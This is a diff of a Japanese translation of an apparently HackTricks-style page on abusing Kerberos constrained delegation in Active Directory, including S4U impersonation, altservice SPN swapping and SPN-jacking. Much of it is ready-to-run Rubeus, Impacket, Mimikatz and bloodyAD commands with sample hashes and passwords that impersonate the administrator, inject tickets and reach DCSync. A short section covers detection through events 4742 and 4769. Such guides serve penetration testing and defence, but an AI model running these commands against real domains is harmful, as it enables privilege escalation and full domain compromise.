@@ -1,21 +1,21 @@
-# Constrained Delegation
+# <span class="translation-source-anchor" id="constrained-delegation"></span>制約付き委任
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Constrained Delegation
+## <span class="translation-source-anchor" id="constrained-delegation-1"></span>制約付き委任
 
-これを使うと、Domain adminは、コンピューターが任意のマシン上の任意の**サービス**に対して、**ユーザーまたはコンピューターになりすます**ことを**許可**できます。
+これを使用すると、ドメイン管理者は、コンピューターが任意のマシンの**サービス**に対して**ユーザーまたはコンピューターになりすます**ことを**許可**できます。
 
-- **Service for User to self (_S4U2self_):** **SPNを所有する**サービスアカウントは通常、任意のユーザーに代わって自身宛てのTGSを取得できます。そのアカウントに[userAccountControl](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>)の[TrustedToAuthForDelegation](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>)（T2A4D）も設定されている場合、そのTGSは**forwardable**になります。これにより、protocol transitionを使ったclassic constrained delegationが実用的になります。
-- **Service for User to Proxy(_S4U2proxy_):** **サービスアカウント**は、**msDS-AllowedToDelegateTo**に列挙されたSPNに対して、ユーザーに代わってTGSを取得できます。S4U2Proxyで使う証拠チケットは、委任元サービス宛ての**forwardable**チケットである必要があります。これは、被害者から取得した実際のクライアントからサービスへのチケットか、**S4U2Self + T2A4D**で生成したチケットのいずれかです。
+- **ユーザー自身へのサービス (_S4U2self_)：** 通常、**SPNを所有するサービスアカウント**は、任意のユーザーに代わって自身宛てのTGSを取得できます。そのアカウントの _userAccountControl_ に[TrustedToAuthForDelegation](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) (T2A4D) も設定されている場合、そのTGSは**転送可能**となり、これによってプロトコル遷移が**従来型の制約付き委任**で直接役立ちます。
+- **ユーザーの代理としてサービスを利用 (_S4U2proxy_)：** **サービスアカウント**は、**msDS-AllowedToDelegateTo**に列挙されたSPN宛てに、ユーザーに代わってTGSを取得できます。S4U2Proxyで使用する証拠チケットは、委任先サービスに対する**転送可能な**チケットでなければなりません。これは、被害者から取得した実際のクライアント・サービス間チケット、または**S4U2Self + T2A4D**で生成したチケットのいずれかです。
 
-**注**: ADでユーザーに「_Account is sensitive and cannot be delegated_」が設定されている場合、または**Protected Users**のメンバーである場合、通常、constrained delegationによる**なりすましはできません**。最新のドメインでは、委任が有効なアカウントを標的にする際、RC4のみを前提とせず、**AES**の情報を優先してください。
+**注意**：ADでユーザーに「_アカウントは機密であり、委任できない_」のマークが付いている場合、または**Protected Users**のメンバーである場合、通常、制約付き委任を通じてそのユーザーに**なりすますことはできません**。最新のドメインでは、委任が有効なアカウントを対象とする際、RC4のみを前提とせず、**AES**の素材を優先してください。
 
-つまり、**サービスのハッシュを侵害**すれば、ユーザーに**なりすまし**、指定されたマシン上の任意の**サービス**に対して、そのユーザーに代わって**アクセス**を取得できます（**privesc**の可能性があります）。
+つまり、**サービスのハッシュを侵害**すると、**ユーザーになりすまし**て、そのユーザーに代わり、指定されたマシン上の任意の**サービス**への**アクセス**を取得できます（**権限昇格**の可能性あり）。
 
-さらに、**アクセスできるのは、ユーザーがなりすませるサービスだけではなく、あらゆるサービス**です。SPN（要求されたサービス名）は検証されないためです（チケット内のこの部分は暗号化も署名もされていません）。そのため、**CIFS service**にアクセスできれば、たとえばRubeusの`/altservice`フラグを使って**HOST service**にもアクセスできます。同じSPN差し替えの弱点は、**Impacket getST -altservice**などのツールでも悪用されます。
+さらに、**ユーザーがなりすませるサービスだけでなく、あらゆるサービスにアクセスできます**。SPN（要求されたサービス名）は検証されないためです（チケット内のこの部分は暗号化も署名もされていません）。したがって、**CIFSサービス**にアクセスできる場合、たとえばRubeusの`/altservice`フラグを使って**HOSTサービス**にもアクセスできます。同じSPN差し替えの脆弱性は、**Impacket getST -altservice**などのツールでも悪用されます。
 
-また、**DCSync**を悪用するには、DC上の**LDAP serviceへのアクセス**が必要です。
+また、**DC上のLDAPサービスへのアクセス**は、**DCSync**を悪用するために必要です。
 
 ```bash:Enumerate
 # Powerview
@@ -35,33 +35,33 @@ bloodyAD -H dc.corp.local -d corp.local -u user -p 'Password123!' msldap constra
 bloodyAD -H dc.corp.local -d corp.local -u user -p 'Password123!' msldap s4u2proxy
 ```
 
-**オペレーター向け注記:** **gMSA/sMSA** のレビューでは、**ADUC** や BloodHound のスクリーンショットだけを信用しないでください。これらのアカウントでは通常の Delegation タブが表示されないことが多いため、**`userAccountControl`** と **`msDS-AllowedToDelegateTo`** の属性を直接列挙してください。
+**オペレーター向けメモ：** **gMSA/sMSA**の確認では、**ADUC**やBloodHoundのスクリーンショットだけを信用しないでください。これらのアカウントでは通常の「委任」タブが表示されないことがよくあるため、生の **`userAccountControl`** 属性と **`msDS-AllowedToDelegateTo`** 属性を直接列挙してください。
 
 ```bash:Quick Way
 # Generate TGT + TGS impersonating a user knowing the hash
 Rubeus.exe s4u /user:sqlservice /domain:testlab.local /rc4:2b576acbe6bcfda7294d6bd18041b8fe /impersonateuser:administrator /msdsspn:"CIFS/dcorp-mssql.dollarcorp.moneycorp.local" /altservice:ldap /ptt
 ```
 
-### Protocol-transition と Kerberos-only の constrained delegation
+### <span class="translation-source-anchor" id="protocol-transition-vs-kerberos-only-constrained-delegation"></span>プロトコル遷移とKerberosのみの制約付き委任
 
-侵害したアカウントが **T2A4D** を持つ場合、通常はサービスキー/TGTのみで **`S4U2Self -> S4U2Proxy`** の完全なチェーンを実行できます。<sup>[[2]](#references)</sup>
+侵害したアカウントに**T2A4D**が設定されていれば、通常、サービスキー/TGTだけで **`S4U2Self -> S4U2Proxy`** の一連の手順を完了できます。<sup>[[2]](#references)</sup>
 
-**`msDS-AllowedToDelegateTo`**（従来の **「Use Kerberos only」** モード）しか持たない場合でも、delegation を悪用できることがありますが、S4U2Proxy の evidence ticket は、delegating service 宛ての **forwardable user-to-service ticket** である必要があります。方法の1つは、被害者の TGS を **LSASS/ccache** から取得し、第2段階に渡すことです（Rubeus の `/tgs:`）。**non-forwardable** な S4U2Self ticket は、従来の constrained delegation では不十分です。それしか evidence ticket がない場合は、代わりに [Resource-based Constrained Delegation](resource-based-constrained-delegation.md) を確認してください。<sup>[[2]](#references)</sup>
+**`msDS-AllowedToDelegateTo`** のみが設定されている場合（従来型の **「Kerberosのみを使用」** モード）、委任を悪用できる可能性はありますが、S4U2Proxyの証拠チケットは、委任先サービスに対する**転送可能なユーザー・サービス間チケット**でなければなりません。方法の1つは、**LSASS/ccache**から被害者のTGSを取得し、第2段階に渡すことです（Rubeusでは`/tgs:`を使用）。**転送不可能な** S4U2Selfチケットだけでは、従来型の制約付き委任には**不十分**です。それしか証拠チケットがない場合は、代わりに[リソースベースの制約付き委任](resource-based-constrained-delegation.md)を確認してください。<sup>[[2]](#references)</sup>
 
-条件次第では、最初に delegating service への [RBCD](resource-based-constrained-delegation.md) hop を行う方法もあります。対象ユーザーとサービス向けの **forwardable** ticket が生成された場合、その ticket を、後続の Kerberos-only S4U2Proxy hop の evidence として試すことができます。最初の ticket の flags、delegating service の SPN、対象の allow-list、およびユーザーの delegation 制限を確認してください。RBCD 属性を制御できるだけでは、2番目の hop が成立するとは限りません。
+もう1つの条件付きの方法は、最初に委任先サービスへの[RBCD](resource-based-constrained-delegation.md)ホップを行うことです。目的のユーザーとサービスに対する**転送可能な**チケットが生成されれば、そのチケットを、後続のKerberosのみのS4U2Proxyホップの証拠として検証できます。最初のチケットのフラグ、委任先サービスのSPN、そのターゲット許可リスト、ユーザーに対する委任制限を確認してください。RBCD属性を制御できるだけでは、第2ホップが成立するとは限りません。
 
-### ドメイン間 constrained delegation に関する注意点（2025+）
+### <span class="translation-source-anchor" id="cross-domain-constrained-delegation-notes-2025"></span>ドメイン間の制約付き委任に関する注意事項（2025年以降）
 
-**Windows Server 2012/2012 R2** 以降、KDC は S4U2Proxy の拡張を通じて、ドメイン/フォレストをまたぐ **constrained delegation** をサポートしています。最新のビルド（Windows Server 2016–2025）でもこの動作は維持され、protocol transition を示す2つの PAC SID が追加されています。<sup>[[1]](#references)</sup>
+**Windows Server 2012/2012 R2**以降、KDCはS4U2Proxy拡張を通じて**ドメイン／フォレストをまたぐ制約付き委任**をサポートしています。最新のビルド（Windows Server 2016～2025）でもこの動作は維持され、プロトコル遷移を示すPAC SIDが2つ追加されています。<sup>[[1]](#references)</sup>
 
-- ユーザーが通常どおり認証した場合は `S-1-18-1` (**AUTHENTICATION_AUTHORITY_ASSERTED_IDENTITY**)。
-- サービスが protocol transition を通じて ID を主張した場合は `S-1-18-2` (**SERVICE_ASSERTED_IDENTITY**)。
+- ユーザーが通常どおり認証された場合は、`S-1-18-1`（**AUTHENTICATION_AUTHORITY_ASSERTED_IDENTITY**）。
+- サービスがプロトコル遷移を通じてIDをアサートした場合は、`S-1-18-2`（**SERVICE_ASSERTED_IDENTITY**）。
 
-ドメイン間で protocol transition が使われた場合、PAC 内に `SERVICE_ASSERTED_IDENTITY` が含まれることを確認してください。これは S4U2Proxy のステップが成功したことを示します。<sup>[[1]](#references)</sup>
+ドメイン間でプロトコル遷移を使用した場合、PAC内に`SERVICE_ASSERTED_IDENTITY`が含まれていることを確認してください。これはS4U2Proxyの処理が成功したことを示します。<sup>[[1]](#references)</sup>
 
-### Impacket / Linux ツール（altservice と full S4U）
+### <span class="translation-source-anchor" id="impacket--linux-tooling-altservice--full-s4u"></span>Impacket／Linuxツール（altserviceと完全なS4U）
 
-最近の Impacket（0.11.x+）では、Rubeus と同じ S4U chain と SPN swapping が利用できます。<sup>[[2]](#references)</sup>
+最近のImpacket（0.11.x以降）では、Rubeusと同じS4UチェーンおよびSPNの入れ替えが利用できます。<sup>[[2]](#references)</sup>
 
 ```bash
 # Get TGT for delegating service (hash/aes)
@@ -82,18 +82,18 @@ tgssub.py -in Administrator.ccache -out Administrator_HOST.ccache -altservice ho
 export KRB5CCNAME=Administrator_HOST.ccache
 ```
 
-ユーザーの ST を先に偽造する場合（例: オフラインで hash のみを使う場合）は、**ticketer.py** と **getST.py** を組み合わせて S4U2Proxy を実行します。すでに有効な ccache があり、同じホストの service class を入れ替えるだけなら、**tgssub.py** も便利です。現在の既知の問題（偽造した ST が SPN key と一致しない場合の KRB_AP_ERR_MODIFIED）については、Impacket の issue #1713 を参照してください。<sup>[[2]](#references)</sup>
+ユーザーのSTを先に偽造する場合（例：オフラインのハッシュしかない場合）は、S4U2Proxyに**ticketer.py**と**getST.py**を組み合わせてください。動作するccacheがすでにあり、同じホストのサービスクラスだけを入れ替えたい場合は、`tgssub.py`も便利です。現在の既知の問題については、Impacketの未解決課題 #1713 を参照してください（偽造したSTがSPNキーと一致しない場合のKRB_AP_ERR_MODIFIED）。<sup>[[2]](#references)</sup>
 
-### SPN-jacking: constrained delegation のターゲットをリダイレクトする
+### <span class="translation-source-anchor" id="spn-jacking-redirecting-a-constrained-delegation-target"></span>SPNジャッキング：制約付き委任の対象をリダイレクトする
 
-従来の constrained delegation が許可するのは、`msDS-AllowedToDelegateTo` に指定された**SPN 文字列**であり、変更不可能なターゲット SID ではありません。S4U2Proxy 中に KDC は、その SPN を現在所有しているアカウントを解決し、そのアカウントの長期 key で service ticket を暗号化します。そのため、委任アカウントを制御し、別のサービスまたはコンピューターアカウントに対する `WriteSPN` を持っていれば、`SeEnableDelegationPrivilege` がなくても、変更されていない委任制約の転送先を変更できます。<sup>[[5]](#references)[[6]](#references)</sup>
+従来の制約付き委任では、不変のターゲットSIDではなく、`msDS-AllowedToDelegateTo`内の**SPN文字列**が許可されます。S4U2Proxyの実行時に、KDCは現在そのSPNを所有しているアカウントを解決し、そのアカウントの長期キーでサービスチケットを暗号化します。そのため、委任元アカウントを制御し、別のサービス／コンピューターアカウントに対する`WriteSPN`権限があれば、`SeEnableDelegationPrivilege`がなくても、変更されていない委任制約の転送先を変更できます。<sup>[[5]](#references)[[6]](#references)</sup>
 
-次の 2 つの手法があります。<sup>[[5]](#references)</sup>
+次の2つの方法があります。<sup>[[5]](#references)</sup>
 
-- **Ghost SPN-jacking:** 元の所有者が削除、名前変更、または SPN の削除を行ったために、許可された SPN の所有者がいなくなっている状態です。目的のターゲットアカウントに直接追加します。
-- **Live SPN-jacking:** SPN が引き続き元のアカウントに属している状態です。重複 SPN の検証によって通常は転送先への書き込みがブロックされるため、両方のオブジェクトに対する `WriteSPN` が必要です。元のアカウントから削除し、ターゲットに追加して ticket を取得した後、元の登録を復元します。
+- **ゴーストSPNジャッキング：** 以前の所有者が削除、名前変更された、またはSPNを削除されたため、許可済みSPNが孤立している場合です。そのSPNを目的のターゲットアカウントに直接追加します。
+- **ライブSPNジャッキング：** SPNが引き続きソースアカウントに属している場合です。通常、SPNの重複検証によって宛先への書き込みは拒否されるため、両方のオブジェクトに`WriteSPN`が必要です。ソースからSPNを削除し、ターゲットに追加してチケットを取得した後、元の登録状態に戻します。
 
-以下の抽象化された Linux の手順では、許可された SPN を移動し、侵害した委任プリンシパルとして S4U を実行してから、ticket のサービス名を新しいターゲット上の利用可能なサービスに書き換えます。<sup>[[5]](#references)[[6]](#references)</sup>
+以下に示す抽象化されたLinuxでの手順では、許可されたSPNを移動し、侵害した委任元プリンシパルとしてS4Uを実行してから、チケットのサービス名を新しいターゲット上の有用なサービスに書き換えます。<sup>[[5]](#references)[[6]](#references)</sup>
 
 ```bash
 # Omit this deletion for a ghost SPN
@@ -108,13 +108,13 @@ getST.py -dc-ip "$DC_IP" -spn "$DELEGATED_SPN" \
   "$DOMAIN/$DELEGATING_ACCOUNT:$DELEGATING_PASSWORD"
 ```
 
-`-altservice`は2つ目の独立したプリミティブです。S4U2Proxyチケットは、現在`$DELEGATED_SPN`を所有しているアカウント向けに暗号化されています。チケットサービス名（`sname`）は暗号化されたチケット本体の外部にあるため、ツールを使って、同じアカウントキーを使用する別のサービスクラス／ホスト名に差し替えられます。SPN-jackingは、まずチケットを保護する**アカウントキー**を変更し、サービスクラスの差し替えは、そのチケットを**どこに提示するか**を変更します。<sup>[[5]](#references)[[6]](#references)</sup>
+`-altservice`は、別個の2つ目のプリミティブです。S4U2Proxyチケットは現在`$DELEGATED_SPN`を所有しているアカウント向けに暗号化されています。チケットのサービス名（`sname`）は暗号化されたチケット本文の外側にあるため、ツールを使って、同じアカウントキーを使用するサービスの別のサービスクラス／ホスト名に置き換えられます。SPNジャッキングでは、チケットを保護する**アカウントキー**を先に変更します。一方、サービスクラスの置き換えでは、そのチケットを**提示する場所**を変更します。<sup>[[5]](#references)[[6]](#references)</sup>
 
-稼働中の環境でjackingを行う場合は、正規のサービスを停止させないよう、チケット取得直後に2つのLDAP書き込みを逆順に行ってください。コンピューターアカウントの監査が有効なDCでは、あるコンピューターから`servicePrincipalName`が削除され、直後に別のコンピューターへ追加されたSecurityイベント**4742**を探します。特に、SPNのホスト名が移行先の`dNSHostName`と異なる場合に注目してください。イベント**4769**と相関させます。S4U2Selfではクライアントとサービスに同じアカウントが指定され、S4U2Proxyでは**Transited Services**が設定されます。<sup>[[5]](#references)</sup>
+ライブジャッキングでは、正規のサービスに支障が出ないよう、チケットを取得した直後に2つのLDAP書き込みを元に戻してください。コンピューターアカウントの監査が有効なDCでは、あるコンピューターから`servicePrincipalName`が削除され、間を置かずに別のコンピューターに追加されているセキュリティイベント**4742**を探してください。特に、SPNのホスト名が宛先の`dNSHostName`と異なる場合に注目します。イベント**4769**と関連付けて確認します。S4U2Selfではクライアントとサービスに同じアカウントが指定され、S4U2Proxyでは**Transited Services**が設定されます。<sup>[[5]](#references)</sup>
 
-### 管理下のアカウントでの委任設定
+### <span class="translation-source-anchor" id="configuring-delegation-on-a-controlled-account"></span>制御下にあるアカウントで委任を構成する
 
-この方法には、コンピューターまたはサービスアカウントの委任属性への**実効的な書き込みアクセス権**（たとえば、`GenericAll`、またはACL変更後の`WriteDACL`）**と**、LDAP変更を行うアカウントのユーザー権利`SeEnableDelegationPrivilege`が必要です。`msDS-AllowedToDelegateTo`の変更にはこの権限が必要であり、オブジェクト制御権限だけでは回避できないとMicrosoftは定めています。**bloodyAD**などのLDAPクライアントでprotocol-transition delegationを設定する前に、両方の前提条件を確認してください。<sup>[[Microsoft ADTS modify-operation security checks](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/c714e48c-ea21-48b0-913d-fc065ab3dda3)]</sup>
+この方法には、コンピューターアカウントまたはサービスアカウントの委任属性に対する**実効書き込み権限**（たとえば`GenericAll`、または`WriteDACL`の後にACLを変更する権限）**と**、LDAPを変更するアカウントのユーザー権利`SeEnableDelegationPrivilege`が必要です。Microsoftでは、`msDS-AllowedToDelegateTo`を変更する際にこの権限が必要です。オブジェクト制御権限だけでは、この要件を回避できません。LDAPクライアント（**bloodyAD**など）を使ってプロトコル遷移の委任を設定する前に、両方の前提条件を確認してください。委任を設定します。<sup>[[Microsoft ADTS modify-operation security checks](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/c714e48c-ea21-48b0-913d-fc065ab3dda3)]</sup>
 
 ```bash
 # Set TRUSTED_TO_AUTH_FOR_DELEGATION and point delegation to CIFS/DC
@@ -122,9 +122,9 @@ KRB5CCNAME=owned.ccache bloodyAD -d corp.local -k --host dc.corp.local add uac W
 KRB5CCNAME=owned.ccache bloodyAD -d corp.local -k --host dc.corp.local set object WEBSRV$ msDS-AllowedToDelegateTo -v 'cifs/dc.corp.local'
 ```
 
-既存のコンピューターアカウントは、`ms-DS-MachineAccountQuota` がゼロでも候補になり得ます。このクォータが制限するのは、既定の新規コンピューター作成ルートであり、既存オブジェクトに対する権限ではありません。設定された委任を利用するには、委任元アカウントの鍵またはパスワードを制御できること、有効なサービスプリンシパル名、そして資格情報を委任できる対象ユーザーも必要です。これらの条件と、実効的なディレクトリアクセスは個別に確認する必要があります。
+既存のコンピューターアカウントは、`ms-DS-MachineAccountQuota`が0の場合でも候補になり得ます。このクォータが制限するのは既定の方法による新しいコンピューターの作成であり、既存のオブジェクトに対する権限ではありません。設定済みの委任を利用するには、委任元アカウントのキーまたはパスワードを制御できること、有効なサービスプリンシパル名があること、そして資格情報を委任できる対象ユーザーがいることも必要です。これらの条件と、ディレクトリに対する実効アクセス権は、それぞれ個別に確認する必要があります。
 
-- Step 1: **許可されたサービスのTGTを取得する**
+- ステップ1: **許可されたサービスのTGTを取得する**
 
 ```bash:Get TGT
 # The first step is to get a TGT of the service that can impersonate others
@@ -146,11 +146,11 @@ tgt::ask /user:dcorp-adminsrv$ /domain:sub.domain.local /rc4:8c6264140d5ae7d03f7
 ```
 
 > [!WARNING]
-> コンピューター上でSYSTEM権限を取得しなくても、TGT ticket、RC4、またはAES256を入手する方法はほかにもあります。たとえば、Printer Bugやunconstrain delegation、NTLM relaying、Active Directory Certificate Service abuseなどです。
+> コンピューター上でSYSTEM権限を取得しなくても、Printer Bugや非制約付き委任、NTLMリレー、Active Directory証明書サービスの悪用など、**他にもTGTチケット**や**RC4**、**AES256**を取得する方法があります。
 >
-> **TGT ticket（またはそのハッシュ）さえあれば、コンピューター全体を侵害せずにこの攻撃を実行できます。**
+> **TGTチケット（またはそのハッシュ）があれば、コンピューター全体を侵害せずにこの攻撃を実行できます。**
 
-- Step2: **ユーザーになりすましてサービス用のTGSを取得する**
+- ステップ2: **ユーザーになりすましてサービスのTGSを取得する**
 
 ```bash:Using Rubeus
 # Obtain a TGS of the Administrator user to self
@@ -180,15 +180,15 @@ tgs::s4u /tgt:TGT_dcorpadminsrv$@DOLLARCORP.MONEYCORP.LOCAL_krbtgt~dollarcorp.mo
 Invoke-Mimikatz -Command '"kerberos::ptt TGS_Administrator@dollarcorp.moneycorp.local@DOLLARCORP.MONEYCORP.LOCAL_ldap~ dcorp-dc.dollarcorp.moneycorp.LOCAL@DOLLARCORP.MONEYCORP.LOCAL_ALT.kirbi"'
 ```
 
-[**ired.teamの詳細情報。**](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation) and [**https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61**](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)<sup>[[3]](#references)[[4]](#references)</sup>
+[**詳しくはired.teamをご覧ください。**](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation) また、 [**https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61**](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)<sup>[[3]](#references)[[4]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [Kerberosの制約付き委任の概要 (Microsoft Learn, 2025)](https://learn.microsoft.com/en-us/windows-server/security/kerberos/kerberos-constrained-delegation-overview)
-- [2] [Impacketを使った委任の悪用 (パート2): 制約付き委任 (Black Hills, 2025)](https://www.blackhillsinfosec.com/abusing-delegation-with-impacket-part-2/)
-- [3] [Kerberosの制約付き委任 (ired.team)](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation)
-- [4] [Kerberosityがドメインを滅ぼした: Offensive Kerberosの概要 (SpecterOps)](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)
-- [5] [Elad Shamir - SPN-jacking: WriteSPN Abuseにおける例外的なケース](https://www.semperis.com/blog/spn-jacking-an-edge-case-in-writespn-abuse/)
-- [6] [0xdf - HTB Pirate](https://0xdf.gitlab.io/2026/09/05/htb-pirate.html)
+- [1] [Kerberosの制約付き委任の概要（Microsoft Learn、2025年）](https://learn.microsoft.com/en-us/windows-server/security/kerberos/kerberos-constrained-delegation-overview)
+- [2] [Impacketを使った委任の悪用（第2部）：制約付き委任（Black Hills、2025年）](https://www.blackhillsinfosec.com/abusing-delegation-with-impacket-part-2/)
+- [3] [Kerberosの制約付き委任（ired.team）](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation)
+- [4] [Kerberosity Killed the Domain: An Offensive Kerberos Overview（SpecterOps）](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)
+- [5] [Elad Shamir - SPNジャッキング：WriteSPNの悪用における例外的なケース](https://www.semperis.com/blog/spn-jacking-an-edge-case-in-writespn-abuse/)
+- [6] [0xdf - HTB 海賊](https://0xdf.gitlab.io/2026/09/05/htb-pirate.html)
 
 {{#include ../../banners/hacktricks-training.md}}
